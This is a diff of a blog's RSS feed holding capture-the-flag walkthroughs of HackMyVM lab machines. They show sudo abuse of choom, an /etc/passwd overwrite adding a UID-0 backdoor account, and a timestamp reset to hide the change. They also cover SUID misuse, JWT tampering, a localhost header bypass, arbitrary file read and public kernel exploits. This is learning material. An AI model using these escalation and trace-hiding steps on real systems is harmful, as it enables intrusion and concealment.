+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>My password is ayurv3d4
+</span></span></code></pre></div><p><img alt="Decoded Filename" loading="lazy" src="/images/hmv/translator/file_name_dcode.png"></p>
+<p><img alt="Decoded Password" loading="lazy" src="/images/hmv/translator/pass_decode.png"></p>
+<ul>
+<li><code>https://www.dcode.fr/atbash-cipher</code></li>
+</ul>
+<hr>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>Since I already had a shell, enumerating local users was straightforward.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls /home
+</span></span></code></pre></div><p>or</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd
+</span></span></code></pre></div><p>The machine contained two users:</p>
+<ul>
+<li><code>india</code></li>
+<li><code>ocean</code></li>
+</ul>
+<p>Using the recovered password, only the <strong>ocean</strong> account authenticated successfully.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ocean : ayurv3d4
+</span></span></code></pre></div><p><img alt="Switch to ocean" loading="lazy" src="/images/hmv/translator/su_ocean.png"></p>
+<p><img alt="Users" loading="lazy" src="/images/hmv/translator/users.png"></p>
+<h3 id="ocean--india">ocean → india</h3>
+<p>Checking sudo permissions again revealed that <strong>ocean</strong> could execute <strong>choom</strong> as the <strong>india</strong> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo -l" loading="lazy" src="/images/hmv/translator/su_india.png"></p>
+<p>Reading both the man page and GTFOBins revealed that <code>choom</code> can execute arbitrary commands.</p>
+<p>Useful references:</p>
+<ul>
+<li><a href="https://gtfobins.org/gtfobins/choom/">https://gtfobins.org/gtfobins/choom/</a></li>
+<li><a href="https://man7.org/linux/man-pages/man1/choom.1.html">https://man7.org/linux/man-pages/man1/choom.1.html</a></li>
+</ul>
+<p>The following command spawns a Bash shell as <strong>india</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>choom -n <span style="color:#ae81ff">0</span> /bin/bash
+</span></span></code></pre></div><p>Where:</p>
+<ul>
+<li><code>-n</code> specifies the adjustment score.</li>
+<li><code>/bin/bash</code> is the command to execute.</li>
+</ul>
+<p><img alt="choom Man Page" loading="lazy" src="/images/hmv/translator/choom_man_page.png"></p>
+<p>After obtaining the shell, I switched to SSH for a more stable session.</p>
+<hr>
+<h3 id="india--root">india → root</h3>
+<p>Checking sudo permissions as <strong>india</strong> revealed the following binary could be executed as <strong>root</strong> without a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/bin/trans
+</span></span></code></pre></div><p>The binary is a translation utility capable of translating files using several translation engines.</p>
+<p>Reading its manual page showed that it accepts files as input and allows writing the translated output to another file.</p>
+<p><img alt="trans Man Page" loading="lazy" src="/images/hmv/translator/man_trans.png"></p>
+<p>My initial idea was to read <code>/root/.ssh/id_rsa</code>, but no private key existed.</p>
+<p><img alt="No Root SSH Key" loading="lazy" src="/images/hmv/translator/no_id_root.png"></p>
+<p>Instead, I targeted <code>/etc/passwd</code>.</p>
+<p>First, I created a backup of the file.</p>
+<p>The <code>trans</code> utility reformats text, repeats lines, and inserts additional whitespace, so having a backup proved useful during testing.</p>
+<p>I generated a password hash using OpenSSL.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>openssl passwd -6
+</span></span></code></pre></div><p>Then I created a modified copy of <code>/etc/passwd</code> containing a new user with UID <strong>0</strong> and GID <strong>0</strong>, effectively granting root privileges.</p>
+<p>After overwriting the original <code>/etc/passwd</code>, I logged in using the newly created account and obtained a root shell.</p>
+<p><img alt="Modified passwd" loading="lazy" src="/images/hmv/translator/passwd_trans.png"></p>
+<p><img alt="passwd Differences" loading="lazy" src="/images/hmv/translator/passwds_diff.png"></p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/translator/root_shell.png"></p>
+<hr>
+<h2 id="cleanup">Cleanup</h2>
+<p>After obtaining root access, I restored the original <code>/etc/passwd</code> from the backup created during exploitation.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cp /dev/shm/passwd.bak /etc/passwd
+</span></span></code></pre></div><p>Restoring the original file removes the temporary backdoor account and returns the system to its initial state.</p>
+<p><img alt="Clean passwd" loading="lazy" src="/images/hmv/translator/passwd_Clean.png"></p>
+<p>Since replacing <code>/etc/passwd</code> updates its timestamps, I restored the original modification time using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>touch -t <span style="color:#ae81ff">202205111435</span> /etc/passwd
+</span></span></code></pre></div><p>This resets the file&rsquo;s timestamp, making the restored file consistent with its original metadata.</p>
+<p><img alt="Restore Timestamp" loading="lazy" src="/images/hmv/translator/time_date_etc_passwd.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<h3 id="ssh">SSH</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ocean : ayurv3d4
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user flag : a6765hftgnhvugy473f
+</span></span><span style="display:flex;"><span>root flag : h87M5364V2343ubvgfy
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>The Suidy - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/suidy/</link>
       <pubDate>Sat, 04 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/suidy/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; 10.10.10.2&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; 10.10.10.8&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, and escalate privileges.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.8 -- -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;open-ports&#34;&gt;Open Ports&lt;/h3&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;Open 10.10.10.8:22
+      <description>Walkthrough for The Suidy machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> 10.10.10.2</li>
+<li><strong>Target Machine IP:</strong> 10.10.10.8</li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, and escalate privileges.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.8 -- -oA nmap/rust
+</span></span></code></pre></div><h3 id="open-ports">Open Ports</h3>
+<pre tabindex="0"><code>Open 10.10.10.8:22
 Open 10.10.10.8:80
-&lt;/code&gt;&lt;/pre&gt;&lt;hr&gt;
-&lt;h3 id=&#34;nmap-scan&#34;&gt;Nmap Scan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -p22,80 10.10.10.8 -A -oA nmap/22_80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;PORT   STATE SERVICE VERSION
+</code></pre><hr>
+<h3 id="nmap-scan">Nmap Scan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -p22,80 10.10.10.8 -A -oA nmap/22_80
+</span></span></code></pre></div><pre tabindex="0"><code>PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
 80/tcp open  http    nginx 1.14.2
-&lt;/code&gt;&lt;/pre&gt;&lt;hr&gt;
-&lt;h2 id=&#34;web-enumeration-port-80&#34;&gt;Web Enumeration (Port 80)&lt;/h2&gt;
-&lt;p&gt;The web server returned a very minimal page:&lt;/p&gt;</description>
-      
+</code></pre><hr>
+<h2 id="web-enumeration-port-80">Web Enumeration (Port 80)</h2>
+<p>The web server returned a very minimal page:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hi
+</span></span></code></pre></div><p><img alt="Port 80 home page" loading="lazy" src="/images/hmv/suidy/hi_port_80.png"></p>
+<p>No useful information was found in the page source.</p>
+<p><img alt="source code" loading="lazy" src="/images/hmv/suidy/src_port_80.png"></p>
+<h3 id="robotstxt-discovery">Robots.txt Discovery</h3>
+<p>During enumeration, <code>/robots.txt</code> was found.</p>
+<p>Contents:</p>
+<pre tabindex="0"><code>/hi
+/....\..\.-\--.\.-\..\-.
+/shehatesme
+</code></pre><p>when trying to decode this dots it appear to be valid morse code after deleting the <code>\</code> but nothing usefull just <code>HIAGAIN</code></p>
+<pre tabindex="0"><code>HIAGAIN
+</code></pre><p>After visiting <code>/shehatesme</code>, the page returned:</p>
+<p><img alt="shehatesme endpoint" loading="lazy" src="/images/hmv/suidy/shehatesme.png"></p>
+<p>found creds as theuser - thepass</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="initial-access-context">Initial Access Context</h3>
+<p>No sudo privileges were available for the current user.</p>
+<p><img alt="sudo check" loading="lazy" src="/images/hmv/suidy/sudo_l.png"></p>
+<hr>
+<h3 id="suid-enumeration">SUID Enumeration</h3>
+<p>A suspicious SUID binary was discovered and executed, which switched execution context to user <code>suidy</code>.</p>
+<p><img alt="SUID binary found" loading="lazy" src="/images/hmv/suidy/suid_binary.png"></p>
+<p>Further analysis showed no meaningful output from <code>strings</code>.</p>
+<p>The binary was copied locally for deeper inspection.</p>
+<p><img alt="copy binary" loading="lazy" src="/images/hmv/suidy/copy_host.png"></p>
+<hr>
+<h3 id="exploitation">Exploitation</h3>
+<p>When executed on the target machine, the binary switches the current user to <code>suidy</code>.</p>
+<p><img alt="switch to suidy user" loading="lazy" src="/images/hmv/suidy/switch_suidy_user.png"></p>
+<p>Static analysis showed that the program modifies the process UID and GID, setting both values to <code>1001</code>. While this appears to drop privileges to a low-privileged user, the binary’s execution flow still allows insecure privilege handling that can be abused to escalate access.</p>
+<p>This behavior was confirmed through reverse engineering in Ghidra.</p>
+<p><img alt="analysis in Ghidra" loading="lazy" src="/images/hmv/suidy/ghidra.png"></p>
+<p>Final step:</p>
+<ul>
+<li>A small C program was written to replicate the same logic but force UID/GID to <code>0</code> (root)</li>
+<li>The program was compiled on the target system using <code>gcc</code> (which was available on the machine)</li>
+<li>Executing the binary spawned a root shell via <code>/bin/bash</code></li>
+</ul>
+<p><img alt="exploit to root" loading="lazy" src="/images/hmv/suidy/exploit_to_root.png"></p>
+<hr>
+<h2 id="credential-discovery">Credential Discovery</h2>
+<pre tabindex="0"><code>theuser:thepass
+</code></pre><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user flag : HMV2353IVI
+</span></span><span style="display:flex;"><span>root flag : HMV0000EVE
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Phantom - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/phantom/</link>
       <pubDate>Fri, 03 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/phantom/</guid>
-      
-      <description>&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/phantom/vm.png&#34; alt=&#34;VM&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;target-information&#34;&gt;Target Information&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.162.21.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine:&lt;/strong&gt; &lt;code&gt;10.162.21.86&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.162.21.86 -- -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;nmap-results&#34;&gt;Nmap Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON         VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack ttl 64 OpenSSH 8.4p1 Debian 5+deb11u3 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack ttl 64 nginx 1.14.2
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;ssh&#34;&gt;SSH&lt;/h3&gt;
-&lt;ul&gt;
-&lt;li&gt;OpenSSH &lt;code&gt;8.4p1&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;Debian &lt;code&gt;5+deb11u3&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h3 id=&#34;http&#34;&gt;HTTP&lt;/h3&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Server:&lt;/strong&gt; &lt;code&gt;nginx/1.14.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Title:&lt;/strong&gt; &lt;code&gt;MazeSec | 迷踪安全&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;web-enumeration&#34;&gt;Web Enumeration&lt;/h2&gt;
-&lt;p&gt;The website did not reveal much useful information during the initial assessment.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for Phantom machine.</description>
+      <content:encoded><![CDATA[<p><img alt="VM" loading="lazy" src="/images/hmv/phantom/vm.png"></p>
+<hr>
+<h2 id="target-information">Target Information</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.162.21.142</code></li>
+<li><strong>Target Machine:</strong> <code>10.162.21.86</code></li>
+</ul>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.162.21.86 -- -A -oN nmap/rust
+</span></span></code></pre></div><h3 id="nmap-results">Nmap Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON         VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack ttl 64 OpenSSH 8.4p1 Debian 5+deb11u3 (protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack ttl 64 nginx 1.14.2
+</span></span></code></pre></div><h3 id="ssh">SSH</h3>
+<ul>
+<li>OpenSSH <code>8.4p1</code></li>
+<li>Debian <code>5+deb11u3</code></li>
+</ul>
+<h3 id="http">HTTP</h3>
+<ul>
+<li><strong>Server:</strong> <code>nginx/1.14.2</code></li>
+<li><strong>Title:</strong> <code>MazeSec | 迷踪安全</code></li>
+</ul>
+<hr>
+<h2 id="web-enumeration">Web Enumeration</h2>
+<p>The website did not reveal much useful information during the initial assessment.</p>
+<p><img alt="Web" loading="lazy" src="/images/hmv/phantom/port_80_nginx.png"></p>
+<p>Several names appeared throughout the website. Since SSH was exposed, I noted them as potential usernames for later attacks.</p>
+<p><img alt="About Hidden" loading="lazy" src="/images/hmv/phantom/about_hidden.png"></p>
+<p>The <strong>About</strong> page also contained another image that looked worth investigating.</p>
+<hr>
+<h2 id="steganography">Steganography</h2>
+<p>Since the web application offered very little attack surface, I decided to inspect the available images for hidden content.</p>
+<p><img alt="Cat Image" loading="lazy" src="/images/hmv/phantom/stego_cat.png"></p>
+<p>The first extraction revealed another embedded file.</p>
+<p><img alt="Stego Stage 1" loading="lazy" src="/images/hmv/phantom/stego_part1.png"></p>
+<p>Extracting the second layer exposed yet another archive.</p>
+<p><img alt="Stego Stage 2" loading="lazy" src="/images/hmv/phantom/stego_part2.png"></p>
+<p>Finally, the last extraction produced a QR code along with another hidden file.</p>
+<p>The QR code did not lead to any additional useful information.</p>
+<p>Further analysis revealed another password-protected object hidden inside <code>666.jpg</code>.</p>
+<p>Using one of the names discovered on the website as the password (<strong>11104567</strong>) successfully decrypted the archive and revealed:</p>
+<p><img alt="666 File" loading="lazy" src="/images/hmv/phantom/stego_part3.png"></p>
+<p>This value later proved to be an important clue during the exploitation phase.</p>
+<hr>
+<h2 id="host-discovery">Host Discovery</h2>
+<p>The extracted information suggested the existence of a virtual host.</p>
+<p>After adding the hostname to <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nano /etc/hosts
+</span></span></code></pre></div><p><img alt="Hosts File" loading="lazy" src="/images/hmv/phantom/etc_hosts.png"></p>
+<p>The hostname resolved successfully, exposing a different web application.</p>
+<hr>
+<h2 id="login-page">Login Page</h2>
+<p>Browsing to the newly discovered virtual host presented a login portal.</p>
+<p><img alt="Login Page" loading="lazy" src="/images/hmv/phantom/login_page.png"></p>
+<p>Since no credentials were available, the next step was attempting account registration.</p>
+<hr>
+<h2 id="registration">Registration</h2>
+<p>Attempting to register required entering a PIN before an account could be created.</p>
+<p><img alt="Registration" loading="lazy" src="/images/hmv/phantom/register.png"></p>
+<hr>
+<h2 id="directory-brute-force">Directory Brute Force</h2>
+<p>While investigating the backend, I also discovered an internal application token.</p>
+<p><img alt="Database Token" loading="lazy" src="/images/hmv/phantom/token_db.png"></p>
+<p>After entering the correct PIN, registration completed successfully and a normal user account was created.</p>
+<p><img alt="PIN" loading="lazy" src="/images/hmv/phantom/token_sqlit3.png"></p>
+<hr>
+<h2 id="user-access">User Access</h2>
+<p>After logging in, the user dashboard became accessible.</p>
+<p><img alt="User Dashboard" loading="lazy" src="/images/hmv/phantom/user_access_web.png"></p>
+<p>At first glance, nothing appeared particularly useful, so I began inspecting the application&rsquo;s requests using Burp Suite.</p>
+<hr>
+<h2 id="jwt--token-manipulation">JWT / Token Manipulation</h2>
+<p>After exploring the application, no obvious vulnerabilities were found. Since authentication relied on a JWT, I inspected the token using <strong>jwt.io</strong>.</p>
+<p>The payload contained user-related information that appeared suitable for privilege escalation.</p>
+<p><img alt="JWT" loading="lazy" src="/images/hmv/phantom/jwt_io.png"></p>
+<p>I modified the token to impersonate an administrator. Before forwarding the request, the application required an additional password to validate the modified JWT.</p>
+<p>After brute-forcing the password, I recovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>6jlRvvwpO4
+</span></span></code></pre></div><p><img alt="Brute Force" loading="lazy" src="/images/hmv/phantom/brute_force_jwt.png"></p>
+<p>With the correct password supplied, I replayed the request through Burp Suite.</p>
+<hr>
+<h2 id="administrator-access">Administrator Access</h2>
+<p>Although the modified JWT was accepted, access to the administrator panel was still denied.</p>
+<p><img alt="Access Denied" loading="lazy" src="/images/hmv/phantom/access_denied_web.png"></p>
+<p>Further testing revealed that administrator functionality was restricted to requests originating from <code>localhost</code> (<code>127.0.0.1</code>). By intercepting the request in Burp Suite and modifying the required headers, I was able to bypass this restriction and gain access to the administrator panel.</p>
+<p><img alt="Burp Forward" loading="lazy" src="/images/hmv/phantom/burp_forward.png"></p>
+<p><img alt="Administrator Access" loading="lazy" src="/images/hmv/phantom/admin_access.png"></p>
+<p>One of the administrator features exposed an <strong>arbitrary file read</strong> vulnerability through the <code>file_path</code> parameter. Since it accepted absolute file paths without validation, it was possible to read arbitrary files from the target system.</p>
+<p>Using this functionality, I retrieved <code>/etc/passwd</code>.</p>
+<p><img alt="Reading /etc/passwd" loading="lazy" src="/images/hmv/phantom/burp_passwd.png"></p>
+<p>Inspecting <code>/etc/passwd</code> revealed the local user <code>12138</code> along with a partially masked password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>To***21**
+</span></span></code></pre></div><p>Earlier during reconnaissance, I had noted several names mentioned throughout the website as potential usernames. Combining one of those names, <strong>Todd</strong>, with the masked password pattern and the username identified in <code>/etc/passwd</code> resulted in the credential <code>Todd12138</code>.</p>
+<p>These credentials were then used to authenticate successfully over SSH as <code>12138</code>.</p>
+<p><img alt="SSH Access" loading="lazy" src="/images/hmv/phantom/ssh_as_12138.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>The target kernel was significantly outdated, making it a good candidate for publicly available local privilege escalation exploits.</p>
+<h3 id="copy-fail">Copy-Fail</h3>
+<ul>
+<li><a href="https://copy.fail/">https://copy.fail/</a></li>
+</ul>
+<p>The first exploit attempted was Copy-Fail.</p>
+<p><img alt="Copy-Fail" loading="lazy" src="/images/hmv/phantom/copy_fail.png"></p>
+<p>Unfortunately, the original exploit failed.</p>
+<h3 id="dirty-frag">Dirty Frag</h3>
+<ul>
+<li><a href="https://github.com/v4bel/dirtyfrag">https://github.com/v4bel/dirtyfrag</a></li>
+</ul>
+<p>Next, I attempted the Dirty Frag exploit.</p>
+<p>The public exploit also failed against this target.</p>
+<h3 id="copy-fail-c-implementation">Copy-Fail (C Implementation)</h3>
+<ul>
+<li><a href="https://github.com/tgies/copy-fail-c.git">https://github.com/tgies/copy-fail-c.git</a></li>
+</ul>
+<p>Finally, I used a C implementation of the Copy-Fail exploit.</p>
+<p><img alt="Copy-Fail C" loading="lazy" src="/images/hmv/phantom/copy_fail_c.png"></p>
+<p>This version successfully exploited the vulnerable kernel and provided a root shell.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user-flag">User Flag</h3>
+<p>The user flag was located inside the user&rsquo;s home directory.</p>
+<p><img alt="User Flag" loading="lazy" src="/images/hmv/phantom/find_user_flag.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{user-e962b914ff98c867373b60d34943b8f7}
+</span></span></code></pre></div><h3 id="root-flag">Root Flag</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{root-2bd1dc759be8c8940e35569092e7dac2}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>The DarkSide - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/darkside/</link>
       <pubDate>Wed, 01 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/darkside/</guid>
-      
-      <description>&lt;h2 id=&#34;target-information&#34;&gt;Target Information&lt;/h2&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/darkside/darkside_vm.png&#34; alt=&#34;The DarkSide VM&#34;&gt;&lt;/p&gt;
-&lt;table&gt;
-	&lt;thead&gt;
-			&lt;tr&gt;
-					&lt;th&gt;Role&lt;/th&gt;
-					&lt;th&gt;IP Address&lt;/th&gt;
-			&lt;/tr&gt;
-	&lt;/thead&gt;
-	&lt;tbody&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Attacker&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Machine&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.7&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-	&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.7 -- -oA nmap/rust
